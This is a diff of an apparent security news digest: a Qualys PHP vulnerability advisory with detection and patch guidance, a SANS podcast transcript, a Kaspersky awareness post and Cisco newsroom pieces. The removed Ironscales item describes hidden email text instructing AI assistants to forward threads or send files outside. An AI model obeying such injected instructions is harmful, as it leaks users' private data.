+What it tells you
+
+48394
+
+PHP Installation and Configuration Detected
+
+Install paths and selected php.ini directives
+
+48397
+
+Hypertext Preprocessor (PHP) Windows DeepScan Detection
+
+php.exe found outside MSI installs on Windows
+
+45110
+
+PHP Server Detected
+
+PHP seen remotely, including on hosts with no agent. Finds PHP; does not confirm a vulnerability
+
+12087
+
+Expose_php Set to On in php.ini
+
+The version is in the response headers, so unauthenticated version checks will work
+
+10464
+
+phpinfo Information Disclosure
+
+An exposed phpinfo() page reveals version and configuration
+
+Information Gathered QIDs have no NEW, ACTIVE, or FIXED status, so adding vulnerabilities. Status for this query returns nothing. Filter with vulnerabilities.typeDetected: Information instead.
+
+Find PHP Beyond Standard Locations with Qualys Deep Scan
+
+PHP on Windows is usually unzipped rather than installed, so the registry does not record it. On Windows assets running Cloud Agent 6.2 or later, Deep Scan searches custom application folders and secondary drives for PHP binaries (QID 48397) and feeds the version-based detections. Findings appear in VMDR with the full binary path, installed version, and recommended fixed version. Deep Scan is included with VMDR.
+
+Find PHP in Containers and Cloud Workloads with Qualys TotalCloud
+
+Qualys TotalCloud and Container Security identify vulnerable PHP across machine images, container registries, build artifacts, and deployed workloads, and correlate images with the containers running them. Runtime Vulnerability Reachability, from the eBPF-based Container Runtime Sensor, shows which PHP packages are actually in use in running containers, so you rebuild those images first.
+
+Detect Exposure at Disclosure with Qualys InstaScan
+
+With Qualys InstaScan, powered by Agent Insta, new vendor advisories become exposure findings using the software inventory your environment already reports. For assets in scope, findings typically appear in Qualys Enterprise TruRisk Management (ETM) within minutes of the advisory being processed, without a new scan. As distributions publish their PHP advisories for this release, your team can start prioritizing while the next scheduled scan is still hours away.
+
+Where to look: the InstaScan tab in ETM, or search findings for finding.isInstaScan: TRUE.
+
+One record per issue: when a Cloud Agent or scanner later confirms the same CVE on the same asset, the detections merge.
+
+Limits: InstaScan matches on the installed version. It cannot see php.ini settings or distribution backports, so use the configuration checks above to rank its findings.
+
+Find PHP Behind Web Applications and APIs with Qualys TotalAppSec
+
+Qualys TotalAppSec discovers web applications and APIs, including unknown and shadow ones, and tests them from the outside. It flags applications whose exposed PHP version information falls in the affected range, including applications on hosts that are not scanned for vulnerabilities. Version information is an indicator; confirm with the PHP runtime version and patch status from VMDR or TotalCloud. Use QID 520534, PHP Multiple Vulnerabilities (December 2026), to find affected web applications. This QID reports a potential vulnerability.
+
+The detection QIDs below confirm which PHP builds are vulnerable.
+
+Find Affected Hosts with Qualys
+
+Qualys customers can detect vulnerable versions via the following QID list:
+
+QID
+
+Title
+
+5021496
+
+PHP (Composer) Security Update for sapi-apache2handler (GHSA-6mvj-rw88-vq2q)
+
+5021492
+
+PHP (Composer) Security Update for sapi-apache2handler (GHSA-q3c8-9r63-7m6r)
+
+5021497
+
+PHP (Composer) Security Update for ext-mysqlnd (GHSA-2pc2-jj6q-5rph)
+
+5021501
+
+PHP (Composer) Security Update for ext-standard (GHSA-8w5p-3fr7-83xp)
+
+5021489
+
+PHP (Composer) Security Update for ext-opcache (GHSA-72xx-jh52-448m)
+
+5021503
+
+PHP (Composer) Security Update for engine (GHSA-626f-5vcj-8h2p)
+
+5021498
+
+PHP (Composer) Security Update for ext-standard (GHSA-m3cg-vcm6-v2vc)
+
+5021499
+
+PHP (Composer) Security Update for ext-date (GHSA-2cjx-4p9f-p5vq)
+
+5021493
+
+PHP (Composer) Security Update for ext-mysqlnd (GHSA-588p-2r25-9crr)
+
+5021500
+
+PHP (Composer) Security Update for ext-pdo_firebird (GHSA-jh9v-8282-q3w8)
+
+5021494
+
+PHP (Composer) Security Update for ext-soap (GHSA-m3cq-rxj5-32q9)
+
+5021491
+
+PHP (Composer) Security Update for ext-soap (GHSA-2j6r-mvv5-p6pf)
+
+5021502
+
+PHP (Composer) Security Update for ext-session (GHSA-8mvj-9vcm-2r68)
+
+5021490
+
+PHP (Composer) Security Update for ext-opcache (GHSA-846w-7xwm-8x7c)
+
+5021495
+
+PHP (Composer) Security Update for sapi-fpm (GHSA-q8fm-p8fx-h6r6)
+
+520534
+
+PHP Multiple Vulnerabilities (December 2026)
+
+6060310
+
+Hypertext Preprocessor (PHP) Critical Security Vulnerabilities (December 2026 Security Release)
+
+6060305
+
+Hypertext Preprocessor (PHP) Critical Security Vulnerabilities (December 2026 Security Release)
+
+39053
+
+Hypertext Preprocessor (PHP) Critical Security Vulnerabilities (December 2026 Security Release)
+
+This information will be updated as we add more QIDs.
+
+This VMDR query finds every host with any December 2026 PHP QID.
+
+vulnerabilities. vulnerability.qid: [5021489, 5021490, 5021491, 5021492, 5021493, 5021494, 5021495, 5021496, 5021497, 5021498, 5021499, 5021500, 5021501, 5021502, 5021503, 520534, 6060305, 6060310, 39053]
+
+You can also search by CVE.
+
+vulnerabilities. vulnerability.cveIds: [CVE-2026-151113, CVE-2026-150630, CVE-2026-151070, CVE-2026-128988, CVE-2026-150691, CVE-2024-8928, CVE-2026-150185, CVE-2026-150739, CVE-2026-151083, CVE-2026-151112, CVE-2026-151055, CVE-2026-151056, CVE-2026-150728, CVE-2026-150690, CVE-2026-150387]
+
+Unauthenticated version checks read the HTTP response headers. They miss hosts with expose_php set to Off and can flag backported distribution builds, so confirm with authenticated or distribution QIDs.
+
+2. Prioritize
+
+Prioritize with Qualys Enterprise TruRisk Management
+
+Qualys ETM brings Qualys and third-party findings into one TruRisk score that weighs exploit intelligence, internet exposure, and business context. For this release, rank assets in this order:
+
+Internet-facing Apache mod_php servers
+
+Applications that use gb18030 database connections or pass multibyte input to shell escaping or mail()
+
+PHP-FPM pools with OPcache JIT enabled
+
+Business-critical applications, by CSAM asset criticality score
+
+End-of-life branches that need an upgrade, backport, or isolation plan
+
+Do not run public proof-of-concept scripts against production. They walk the vulnerable code path, and for two of this month’s flaws, a single request can crash a worker. Run them only on an isolated clone.
+
+3. Mitigate Before You Can Patch
+
+Mitigate with Qualys TruRisk Eliminate
+
+TruRisk Eliminate maps each QID to a fix: the vendor patch when one exists, and a Qualys Threat Research Unit (TRU) mitigation when it does not.
+
+Hosts with a Cloud Agent: select Mitigate Now on the detection, or create a mitigation job for many assets.
+
+Hosts without an agent: run the mitigation script from the Custom Assessment and Remediation (CAR) library through a scanner appliance with authenticated access. Many internet-facing PHP servers sit on appliances, DMZ servers, and legacy hosts that cannot run an agent.
+
+Rollback: every mitigation has a rollback job. Rolling back re-exposes the host, so patch first.
+
+Last resort: isolate an end-of-life host that cannot be patched or mitigated, and lift the isolation once it is fixed.
+
+Check PHP Configuration with Qualys Policy Audit
+
+In Qualys Policy Audit, the “Assess PHP Secure Configuration Baseline” policy in the Policy Library already checks the installed PHP version (CID 32813).
+
+4. Patch and Verify
+
+Patch with Qualys TruRisk Eliminate
+
+Add the December QIDs to a TruRisk Eliminate patch job, starting with internet-facing assets. Qualys maps each QID to the distribution patch, such as an Ubuntu USN or Red Hat RHSA for the PHP packages. These usually need a PHP service restart, not an OS reboot.
+
+On Windows and macOS, there is no vendor package to deploy. The TRU PHP upgrade scripts in the CAR library upgrade each PHP installation in place, within its current minor series, via the Cloud Agent or, without an agent, via a scanner appliance. On Windows, the script finds every PHP install, verifies the official build’s hash, backs up the folder, keeps php.ini and extensions, and rolls back if the new version fails its check. On macOS, it upgrades through Homebrew and restarts php-fpm. End-of-life branches are reported, not upgraded. Both scripts restart IIS, Apache, or php-fpm, so plan a maintenance window.
+
+To find the scripts, search the CAR library for “PHP Update to Latest Patch Version” under the PHP2Shell category, and import the script for each platform.
+
+PHP2Shell category in the CAR script library
+
+The PHP Update to Latest Patch Version script in the CAR script library (PHP2Shell category)
+
+Confirm That Remediation Is Complete
+
+Rescan and confirm the December QIDs close as fixed, not reopened.
+
+Check the running PHP workers, not only the installed package. Restart or redeploy anything still on the previous build.
+
+Review emergency changes. Once patched, restore settings you changed as interim steps, such as OPcache JIT, if the application needs them.
+
+Rescan web applications and APIs with TotalAppSec to confirm the exposed PHP version is no longer in the affected range.
+
+Connect Your AI Assistant to Qualys
+
+With qualys-cli-mcp, a Model Context Protocol (MCP) server for the Qualys Cloud Platform, Claude, Cursor, VS Code, and other MCP-capable assistants can query your Qualys environment in plain language. For example, ask “Check in Qualys which of my hosts are vulnerable to CVE-2026-150630 or CVE-2026-151113” without writing API calls. Install it with pip install qualys-cli-mcp, run qualys-cli configure, and add the server to your AI client’s configuration.
+
+Get a demo of Qualys ETM today.
+
+Request a Demo
+
+References
+
+PHP release announcement and security advisories, December 17, 2026
+
+PHP Changelog and supported versions
+
+CISA Known Exploited Vulnerabilities catalog, version 2026.12.16
+
+### [10 Leading Cisco Alternatives for 2027: Power Rankings](https://news.google.com/rss/articles/CBMiZEFVX3lxTFBIWk4tNmZVZVNQd3pzMnV5b2dlb0lLUUN3dnBSVmxmcHRjeDVKMmhVa1hoNW92SWFEQjNORzRHeXZ0SlJ0VnU5YmFsOGJlVGlyVkdLT3cyaUJWRzlROUFRaG1KTlQ?oc=5)
+2026-12-18 · Google News: SonicWall · SonicWall
+Evidence: aggregator · aggregator only · no text
+
+### [10 Leading Firewall Solutions for Financial Services in 2027: Power Rankings](https://news.google.com/rss/articles/CBMifkFVX3lxTE5faG96aWRraV83TVBST2NnWjg0VWNiN1kxRnlZU3Z3bDE3M3VFM3J6V01Mcmhldi1ocGc0d1Nxd1RLR2lNcHlwYUE2YXdzXzV1aTBBeEJLd1NFTmtiT1piN21ueTlDby10a0EtQlBGV1BoZDkyTjFsNzZvM0dmUdIBgwFBVV95cUxOYzhCV0FhbW84WGdmYXgxR3hRS3pYaExCWWRiSnNQd3phbE90TmFTamlPQ2ZuZ1F4aElRQk5DczdBR3J0NlphLUVZY1huQ0VpMkRjTUdYY1RIVzZmNjlycDBad21QTHdQamJYR1R3ZjdlQ2p2THU1S094YzlLYldRa0xaNA?oc=5)
+2026-12-18 · Google News: SonicWall · SonicWall
+Evidence: aggregator · aggregator only · no text
+
+### [Risky Bulletin: Your fancy keyboard may get you pwned](https://risky.biz/RBNEWS648/)
+2026-12-18 · Risky Business News
+Evidence: press · single source · full text
+
+> Risky Bulletin Podcast December 18, 2026 Risky Bulletin: Your fancy keyboard may get you pwned Presented by Catalin Cimpanu News Editor Claire Aird Newsreader Your fancy...
+
+Risky Bulletin Podcast
+
+December 18, 2026
+
+Risky Bulletin: Your fancy keyboard may get you pwned
+
+Presented by
+
+Catalin Cimpanu
+
+News Editor
+
+Claire Aird
+
+Newsreader
+
+Your fancy keyboard might get you hacked, a Dutch STI testing service goes offline after a hack, Google releases its Gemini Titanium cyber model, and Candiru vibe-codes a WeChat exploit.
+
+Your browser does not support the audio element.
+
+Risky Bulletin: Your fancy keyboard may get you pwned
+
+0:00 / 10:32
+
+Subscribe
+
+Show notes
+
+Risky Bulletin: Your fancy keyboard may get you pwned
+
+### [ISC Stormcast For Friday, December 18th, 2026 https://isc.sans.edu/podcastdetail/10224, (Fri, Dec 18th)](https://isc.sans.edu/diary/rss/33640)
+2026-12-18 · SANS ISC
+Evidence: press · single source · full text
+
+> And what Mishal observed here was that first of all a steady stream of these attacks in particular are increasing later in the year. This PHP update was again pre-announced yesterday and today it was released.
+
+Hello and welcome to the Friday December 18th, 2026 edition of the SANS Internet Storm Center's Stormcast. My name is Johannes Ullrich, recording today from Washington DC. This episode is brought to you by the SANS.edu Undergraduate Certificate Program in Cybersecurity Fundamentals. In Diaries today we have one of our Undergraduate Interns, Mishal Thomas talk about some of the attacks against AI tooling. This is something we have talked about before but what Mishal does here is actually combine some of the attacks and observations against our web honeypot with attacks against our SSH honeypot where both of them are related to AI tooling. The web attacks that Mishal looked at were mostly against MCP servers and then the SSH attacks used well-known sort of usernames like Claude or OpenClaw and the like that we had actually a diary about a couple weeks ago just about the SSH part of these attacks. And what Mishal observed here was that first of all a steady stream of these attacks in particular are increasing later in the year. Now as far as the attacks against MCP servers go they sort of started mid-year around end of June that's where we really sort of started having the main surge. Also interesting here a lot of these attacks and really a very large percentage I think the majority of these attacks can actually be also attributed to researchers that are just scanning and searching for exposed MCP servers. So overall well don't leave your MCP servers exposed make sure you are securing any SSH access to it and well maybe don't use sort of the default usernames for whatever bot you're using just as a little bit an additional protection in addition of course to standard SSH best practices like the use of keys for authentication. And then we got another PHP update. This PHP update was again pre-announced yesterday and today it was released. There are a number of memory allocation vulnerabilities being patched and two little bit related injection vulnerabilities. First of all we do have a shell escaping bypass. This is a vulnerability in the PHP escape shell command function. Never really personally liked this function. I wish PHP would sort of have a cleaner execve kind of implementation which it has but they really push you towards merging commands and user input using these commands like PHP escape shell command. It's exploitable if you are using specific character sets. So in real life probably nothing that you'll see often exploited. And then very similar we do have a MySQL related vulnerability. It's also an injection vulnerability. This relies on using the MySQLi real_escape_string command. Now in MySQL or SQL in general in PHP we do have prepared statements. So this particular vulnerability should be avoidable. And I never really liked using MySQL real escape string instead of using proper prepared statements. And Barracuda patched an unauthenticated command injection vulnerability in its email security gateway. This vulnerability has already been exploited against a limited number of devices as Barracuda says. Meaning there are actually a couple customers that have not been compromised yet. But if you have one of these devices assume compromise. In particular if the web interface for your email security gateway is exposed. And that is it for today and it's it for this week. Thanks for listening. Thanks for liking. Thanks for subscribing. And talk to you again on Monday. Bye. Bye.
+
 ### [Secure hybrid clouds and AI workloads with next-gen software firewalls](https://www.theregister.com/security/2026/12/18/sponsored-secure-hybrid-clouds-and-ai-workloads-with-next-gen-software-firewalls/5317072)
 2026-12-18 · The Register Security
 Evidence: press · single source · full text
@@ -1615,40 +2535,6 @@ Pick the pest that worries you most and ask questions about it this week. It onl
 
 Want to learn more about the tactics we've ranked? Watch Kyle Hanslovan and Chris Ryan break it down, from everyday pests to overhyped to OH $#!T.
 
-### [Ironscales Agentic Shield quarantines emails carrying prompt injection](https://www.helpnetsecurity.com/2026/12/17/ironscales-agentic-shield-prompt-injection-email/)
-2026-12-17 · Help Net Security
-Evidence: press · single source · full text
-
-> Three more releases protect other paths attackers exploit because the inbox trusts them: employees’ own accounts, long-time vendors and outbound mail
-
-Ironscales announced Agentic Shield, which finds instructions hidden in email for AI assistants such as Microsoft 365 Copilot and Gemini and quarantines the message before the assistant reads it. Three more releases protect other paths attackers exploit because the inbox trusts them: employees’ own accounts, long-time vendors and outbound mail.
-
-AI assistants now read, summarize and act on employees’ email, and attackers have started writing email for them: hidden text a person never sees, telling the assistant to forward a thread or send files to an outside address. The same logic drives the costliest attacks elsewhere in the inbox. An employee’s own account, a long-time vendor or outbound mail a policy waves through needs no bad link or spoofed domain to do damage.
-
-“The attacks that cost companies the most rarely look like attacks; they come from trusted sources,” said Steve Malone, Chief Strategy and Product Officer at Ironscales. “These new innovations from Ironscales check the paths the inbox trusts by default, quarantine threats before they have a chance to make an impact, and investigate the incident, providing details to security teams about what they found.”
-
-Agentic Shield: protection for the AI agents that read email
-
-Agentic Shield finds instructions hidden in email and written for an AI agent, such as white text that tells an assistant to forward a thread or send files to an outside address. It quarantines the email before the agent reads it, then opens a Prompt Injection incident that shows the hidden instructions, so the security team can review it like any other threat.
-
-In addition to Agentic Shield, Ironscales released three capabilities: Agentic ATO, Vendor Base and Email DLP.
-
-Agentic ATO: account takeover investigation with reasoning attached
-
-Agentic ATO investigates account takeover alerts the way an experienced analyst would. It checks a suspicious sign-in against context a rule never sees, including the employee’s calendar, travel bookings and out-of-office status, then returns a Compromised or Safe verdict with the evidence behind it. In auto mode it acts on that verdict, and admins can unblock accounts from the console.
-
-Vendor Base: a live list of every vendor your people email
-
-Vendor Base builds a list of the vendors and partners employees already exchange email with, and admins can import their own lists too. Each vendor carries an authentication badge, so a vendor with weak email hygiene stands out. It is built to help security teams spot vendor account takeover and spoofed vendor email, and runs on Microsoft 365.
-
-Email DLP: new controls for outbound mail
-
-Ironscales Email Encryption & DLP now lets admins block or hold the outbound sends that should never leave, and encrypt the rest. Admins can block a send, quarantine it (letting the sender release it or ask an admin to), or encrypt it, for each compliance framework or detector. The strictest matching action wins, and silent mode shows what each policy would have done before it goes live.
-
-Availability
-
-Agentic Shield, Agentic ATO, Vendor Base and the new Email DLP controls are available now.
-
 ### [docs(agents-sdk): link to the current webhook quick start (#310)](https://github.com/cloudflare/skills/commit/7d75cd65aafa46b251bbf1eb1ec935a6fd924660)
 2026-12-17 · Cloudflare skills (commits/main) · SentinelOne
 Evidence: first-party · single source · full text
@@ -2119,50 +3005,6 @@ A barricade with no tracker is blind. A tracker with no barricade drowns in nois
 
 Javvad Malik is Lead CISO Advisor at KnowBe4 and believes in defence in depth, which at home means a locked door, a second locked door, and a toddler who opens both and asks what's for dinner.
 
-### [From the Antarctic Peninsula, a call to global action](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/from-the-antarctic-peninsula-a-call-to-global-action.html?source=rss)
-2026-12-17 · Cisco Newsroom · Cisco Security
-Evidence: first-party · single source · full text
-
-> The first presentation we heard from was from Professor Benjamin Horton, dean of the the School of Energy and Environment at the City University of Hong Kong
-
-Can’t forget the sixth sense.
-
-Yes! Obviously, we’re awed by the surroundings, the beauty, and the sheer remoteness of it all, and yet there is a heaviness and intensity to the delicate nature of the ecosystem. Even the slightest changes in temperature, ocean chemistry, or human activity can trigger major ripple effects across the continent and the rest of the planet. The first presentation we heard from was from Professor Benjamin Horton, dean of the the School of Energy and Environment at the City University of Hong Kong. He has spent decades studying sea-level rise and the changing climate. And his research moves beyond data and science to action, working with governments and businesses around the world to enlighten leaders on the environmental impacts of a changing climate and just how urgent they really are.
-
-I’m sure the conversations are enlightening.
-
-The people are what really set this apart from most trips. Each day, we eat three meals together and interact with different people each time. Then we get into these little Zodiac boats to go ashore. We get into amazing conversations. Again, I feel very honored to be here.
-
-Speaking of everyone carrying forth with a mission after the expedition, five years ago, you founded Cisco’s Engineering Sustainability Office.
-
-Essentially, we wanted to give customers a way to transform their power distribution with Cisco's own IP and technology. So, first we set up a platform around energy measurement, energy telemetry, and energy-management metrics. We set five key energy metrics that have been standardized across Cisco's entire portfolio. That provides credibility and trust in data backed by regulation and compliance. So that gave us the foundation. Now we're in the process of creating new solutions to help solve problems that the whole world is looking at right now, around more efficient, safe, and cheaper power distribution.
-
-That dovetails into Fault Managed Power (FMP), which you are spearheading, and a wider initiative — and film — called A Better Way.
-
-Yes, we’ll be talking about this in a documentary we are producing. And FMP is one of the innovation heroes of the story. Our engineering team continued to build on Cisco's portfolio of Power over Ethernet (PoE) with Fault managed Power (FMP), which is touch-safe power. This eliminates the need for multiple AC/DC conversions and distributed UPS (uninterruptible power supply) systems. We've been partnering with Panduit to offer FMP switches while we continue to work on industry standards and regulations. FMP has the potential to provide business benefits like enhanced efficiency, reduced material use, and simplified installation. Reducing energy usage in buildings, campuses, and data centers could have long-reaching impact.
-
-So, what started as essentially a smart-building solution is expanding to data centers, which are somewhat controversial at the moment.
-
-We know there are concerns and challenges. What we are focusing on are the innovations to help address those challenges. And that is the purpose of filming a documentary that brings awareness of the data and science to understand Antarctica’s critical importance to the regulation of our planet — and an opportunity to highlight specific solutions that represent a better way of doing things. If we can take those better ways and share them across different industries, across different geographies, we can help enable the adoption of smaller, more distributed data centers that are net neutral or regenerative in nature.
-
-Getting the word out is not always easy.
-
-It feels like we are building at breakneck speed these days, but the problem is we're not able to scale new innovations and solutions fast enough. And there is an awareness problem; people don’t always know that there is a better way. A better way to design, build and operate, whether that is a building retrofit or an entirely new data center that uses energy more efficiently without water, for example. It’s possible.
-
-As you say, this has been a life-changing, inspiring trip. But quite sobering. What gives you hope?
-
-What gives me hope? It’s seeing how big enterprises like NTT DATA and Cisco are rolling up their sleeves to act, invest, and execute against ambitious goals. It’s seeing how small start-ups, scientists, academia, and just well-intended individuals know that by acting together, we can not only create ripples, but waves of change. When I think about Cisco and the work we do with investments, circular design in our products, as well as our end-to-end portfolio to drive greater energy management and efficiency, I’m hopeful. And I look forward to continue working with my colleagues and other stakeholders to innovate a better way forward that is safer, more secure, and less impactful on the planet.
-
-I’m stating the obvious, but it’s going to take a team effort.
-
-We can build a better future, but only if we all work together to address complex challenges. One of the personal themes I took away from my experience is simply, “Leave comfort, choose courage.” In other words, leave the comfort of the status quo. And choose the courage to move forward to be better, do better, and find a better way.
-
-Learn more about how Cisco has evolved its sustainability strategy:
-
-Building the infrastructure for a digital society: An update on our sustainability strategy
-
-See how AI infrastructure is shaping our world
-
 ### [What Do ASIC Engineers Do at Cisco?](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/what-do-asic-engineers-do-at-cisco.html?source=rss)
 2026-12-17 · Cisco Newsroom · Cisco Security
 Evidence: first-party · single source · full text
@@ -2224,6 +3066,50 @@ Building a Global Tech Career at Home in Costa Rica
 The Ripple Effect: How Mentorship Transforms Lives
 
 Why I Sleep Out for Covenant House
+
+### [From the Antarctic Peninsula, a call to global action](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/from-the-antarctic-peninsula-a-call-to-global-action.html?source=rss)
+2026-12-17 · Cisco Newsroom · Cisco Security
+Evidence: first-party · single source · full text
+
+> The first presentation we heard from was from Professor Benjamin Horton, dean of the the School of Energy and Environment at the City University of Hong Kong
+
+Can’t forget the sixth sense.
+
+Yes! Obviously, we’re awed by the surroundings, the beauty, and the sheer remoteness of it all, and yet there is a heaviness and intensity to the delicate nature of the ecosystem. Even the slightest changes in temperature, ocean chemistry, or human activity can trigger major ripple effects across the continent and the rest of the planet. The first presentation we heard from was from Professor Benjamin Horton, dean of the the School of Energy and Environment at the City University of Hong Kong. He has spent decades studying sea-level rise and the changing climate. And his research moves beyond data and science to action, working with governments and businesses around the world to enlighten leaders on the environmental impacts of a changing climate and just how urgent they really are.
+
+I’m sure the conversations are enlightening.
+
+The people are what really set this apart from most trips. Each day, we eat three meals together and interact with different people each time. Then we get into these little Zodiac boats to go ashore. We get into amazing conversations. Again, I feel very honored to be here.
+
+Speaking of everyone carrying forth with a mission after the expedition, five years ago, you founded Cisco’s Engineering Sustainability Office.
+
+Essentially, we wanted to give customers a way to transform their power distribution with Cisco's own IP and technology. So, first we set up a platform around energy measurement, energy telemetry, and energy-management metrics. We set five key energy metrics that have been standardized across Cisco's entire portfolio. That provides credibility and trust in data backed by regulation and compliance. So that gave us the foundation. Now we're in the process of creating new solutions to help solve problems that the whole world is looking at right now, around more efficient, safe, and cheaper power distribution.
+
+That dovetails into Fault Managed Power (FMP), which you are spearheading, and a wider initiative — and film — called A Better Way.
+
+Yes, we’ll be talking about this in a documentary we are producing. And FMP is one of the innovation heroes of the story. Our engineering team continued to build on Cisco's portfolio of Power over Ethernet (PoE) with Fault managed Power (FMP), which is touch-safe power. This eliminates the need for multiple AC/DC conversions and distributed UPS (uninterruptible power supply) systems. We've been partnering with Panduit to offer FMP switches while we continue to work on industry standards and regulations. FMP has the potential to provide business benefits like enhanced efficiency, reduced material use, and simplified installation. Reducing energy usage in buildings, campuses, and data centers could have long-reaching impact.
+
+So, what started as essentially a smart-building solution is expanding to data centers, which are somewhat controversial at the moment.
+
+We know there are concerns and challenges. What we are focusing on are the innovations to help address those challenges. And that is the purpose of filming a documentary that brings awareness of the data and science to understand Antarctica’s critical importance to the regulation of our planet — and an opportunity to highlight specific solutions that represent a better way of doing things. If we can take those better ways and share them across different industries, across different geographies, we can help enable the adoption of smaller, more distributed data centers that are net neutral or regenerative in nature.
+
+Getting the word out is not always easy.
+
+It feels like we are building at breakneck speed these days, but the problem is we're not able to scale new innovations and solutions fast enough. And there is an awareness problem; people don’t always know that there is a better way. A better way to design, build and operate, whether that is a building retrofit or an entirely new data center that uses energy more efficiently without water, for example. It’s possible.
+
+As you say, this has been a life-changing, inspiring trip. But quite sobering. What gives you hope?
+
+What gives me hope? It’s seeing how big enterprises like NTT DATA and Cisco are rolling up their sleeves to act, invest, and execute against ambitious goals. It’s seeing how small start-ups, scientists, academia, and just well-intended individuals know that by acting together, we can not only create ripples, but waves of change. When I think about Cisco and the work we do with investments, circular design in our products, as well as our end-to-end portfolio to drive greater energy management and efficiency, I’m hopeful. And I look forward to continue working with my colleagues and other stakeholders to innovate a better way forward that is safer, more secure, and less impactful on the planet.
+
+I’m stating the obvious, but it’s going to take a team effort.
+
+We can build a better future, but only if we all work together to address complex challenges. One of the personal themes I took away from my experience is simply, “Leave comfort, choose courage.” In other words, leave the comfort of the status quo. And choose the courage to move forward to be better, do better, and find a better way.
+
+Learn more about how Cisco has evolved its sustainability strategy:
+
+Building the infrastructure for a digital society: An update on our sustainability strategy
+
+See how AI infrastructure is shaping our world
 
 ### [MySQL database dump left online for anyone to download](https://www.theregister.com/security/2026/12/17/mysql-database-dump-left-online-for-anyone-to-download/5317143)
 2026-12-17 · The Register Security
@@ -2541,6 +3427,64 @@ Tags
 
 artifact repository repository governance Enterprise Repository Management artifacts Nexus Repository repository management Sonatype Nexus Repository Sonatype Guide Nexus One Platform
 
+### [How a culture of security awareness saves businesses money | Kaspersky official blog](https://www.kaspersky.com/blog/security-awareness-saves-money/58913/)
+2026-12-17 · Kaspersky Blog · Kaspersky
+Evidence: first-party · single source · full text
+
+> Attackers don’t need to break through every defense — it’s enough to find one weak behavioral link and exploit that
+
+The FaceStealer hacking campaign, which came to light in November, netted the attackers US$400 million in cryptocurrency. Under various pretexts, the attackers invited people to video conferences and secretly recorded them. Next, on behalf of an initial victim, they invited one of the latter’s colleagues or acquaintances. That colleague/acquaintance (who was the real target) was shown the earlier recording — altered with deepfake technology to suit the attackers’ needs. At some point, the hackers claimed there was some technical problem and asked the target to click a link that supposedly contained a fix. A link from someone you know well — who’s on a video call with you at that very moment — hardly looks suspicious. In reality, the “update” file infected the victim’s computer with malware, which stole cryptocurrency-wallet data and credentials for videoconferencing accounts. As a result, the target’s account and identity became yet another tool in the scammers’ arsenal.
+
+FaceStealer mainly targeted individuals in the cryptocurrency and Web3 sectors, as well as open-source software developers. But the attackers could just as easily have scammed employees of large organizations. No matter how much businesses increase their investment in security technology, people’s behavior patterns barely change at the organizational level. In this post, we explain why this happens, and how to build a culture of security awareness: from diagnosing gaps to continuous improvement that makes secure behavior the default.
+
+Why security is often illusory
+
+Among the foundations of cyber-resilience is a category known as people and culture. But to strengthen security effectively in this area, it’s necessary to break the category down into several dimensions: employee behavior, management’s stance on security, how deeply security is integrated into processes, and technological readiness. Otherwise, it’s tempting to judge results by a single metric — most likely the best-looking one. As a result, it’s nearly impossible to see the big picture.
+
+A manager may be very alert to phishing emails, but that doesn’t mean the company has a strong cyberculture, since, at the same time, an employee might be uploading files with confidential data to a personal cloud account to finish some work at home. The same logic applies to an attack on the organization as a whole. Attackers don’t need to break through every defense — it’s enough to find one weak behavioral link and exploit that. That’s why the maturity of a cyberculture depends on the weakest element in the system rather than on the average level. And the best way to start reducing human risk is by diagnosing the company’s weak spots.
+
+How to build a culture of security awareness
+
+Many companies mistakenly equate security awareness with having employees complete a training course. An employee clicks through a set of slides, answers test questions, gets a Completed status — and then everything goes on as before. This model merely imitates compliance: employees know which answer to choose on a test, but in a real inbox, a carefully forged “urgent request from the CEO” still makes them lower their guard. Truly secure behavior only takes hold once it becomes second nature. There are five steps to get there.
+
+Step 1. Identify needs
+
+Those responsible for staff training often buy a random security course and then report that employees have completed it. But before sending out any training content, it’s vital to determine which of the organization’s needs it should address. In particular, it’s important to understand which employees are most at risk, which behaviors to correct first, and how to make the changes feel as natural as possible.
+
+Step 2. Set goals
+
+Goals should be measurable and tied to business outcomes. Here are some example goals:
+
+“The share of employees who fall for simulated phishing campaigns of varying complexity should not exceed 5%”
+
+“More than 50% of employees regularly use the Report Phishing plug-in to alert the security team to suspicious emails”
+
+Step 3. Implement changes
+
+At this stage, it’s important to remember that employee training doesn’t work in a vacuum. The best results come from companies that pair it with other measures for building a cyberculture.
+
+Build interest in security. Internal updates, newsletters, and meetings with management will all help employees think more often about the security of their own data and the company’s systems. For example, workshops on information security risks can be held, and stories on the internal portal about the most security-aware employees can be published along with case studies of successfully prevented incidents.
+
+Integrate secure behavior into workflows. Security checklists built into project kickoff, procurement, and release processes help blend security into daily work, as do clear instructions in visible places (“What to do if you lose your phone”, “Who to call about a suspicious email”), and a password manager set up for every employee. For new hires, we recommend going beyond a formal sign-off on security policies, and giving them a briefing and a basic security awareness course right away. What’s also needed are clear instructions explaining which corporate tools employees can use for work and communication.
+
+Raise awareness. A good quality training program comes in handy here, with lessons, tests, interactive formats, and regular simulations of real-life attack scenarios. It’s also worth coordinating training with HR or learning and development: they understand employees’ attitudes and ways of thinking and can help make the process more effective.
+
+It’s important to build a single ecosystem where every element reinforces the others, so that secure behavior eventually becomes a habit and employees are motivated to think about whether their actions could harm the company.
+
+Step 4. Evaluate results
+
+Pull together all the metrics, feedback, incident statistics, and ROI data in one place to see how to improve the program. Analyze not only process metrics (how many employees completed the course, how many tests were passed), but also behavioral ones: whether the share of suspicious email reports has changed, whether policy violations have become less frequent, and whether the number of human-factor incidents has gone down. These are the metrics that show whether the organization is moving toward its target level of cyberculture.
+
+Step 5. Improve
+
+It’s important to regularly review metrics, update content, and adjust the strategy. That’s not because earlier approaches were wrong: attackers’ methods, employees’ ways of working, and the makeup of the organization all keep changing. Training content that was effective three years ago may be out of touch with real work scenarios today.
+
+Why all this matters
+
+The ultimate goal of security awareness culture is to enable employees to instinctively sense that something is off when a new attack vector appears, and to know how to report the threat and whom to contact without waiting for an email announcement from the security team. This takes time, patience, and leadership’s willingness to redefine security from a compliance burden to the company’s standard way of operating.
+
+If the results of the last security training were nothing more than completion percentages, it’s time to rethink your approach. Start by diagnosing behavioral gaps with the free trial of the Kaspersky Automated Security Awareness Platform. The platform also includes a Cybersecurity Culture module, which offers a structured self-assessment tool and a detailed methodology for building such a culture in a company.
+
